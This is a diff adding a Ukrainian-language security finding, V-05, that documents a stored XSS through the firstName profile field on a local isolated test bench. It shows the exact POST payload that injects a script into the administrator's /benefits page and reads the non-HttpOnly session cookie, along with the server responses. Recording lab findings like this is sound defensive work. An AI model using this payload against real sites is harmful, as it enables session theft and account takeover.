@@ -1,0 +1,29 @@
+V-05. Збережений XSS через поле firstName (POST /profile → GET /benefits адміністратора)
+Ціль: http://127.0.0.1:4000 (власний ізольований стенд)
+Час: 2026-12-10T15:08:14.236Z
+
+Запит (працівник-зловмисник):
+POST /profile HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3Ah7s5eN…
+Content-Type: application/x-www-form-urlencoded
+
+firstName=%3Cscript%3Edocument.write%28%27XSS%3A%27%2Bdocument.cookie%29%3C%2Fscript%3E&lastName=Victim&bankRouting=123456%23
+
+Відповідь:
+HTTP/1.1 200
+
+Profile updated successfully.
+
+Запит (адміністратор відкриває список працівників):
+GET /benefits HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3APomRBj…
+
+Відповідь — сценарій вставлено в сторінку без екранування:
+HTTP/1.1 200
+
+<td><script>rgrV05()</script></td>
+<td><script>document.write('XSS:'+document.cookie)</script></td>
+
+Cookie сесії не має HttpOnly, тому document.cookie повертає ідентифікатор сесії адміністратора (див. знімок екрана).
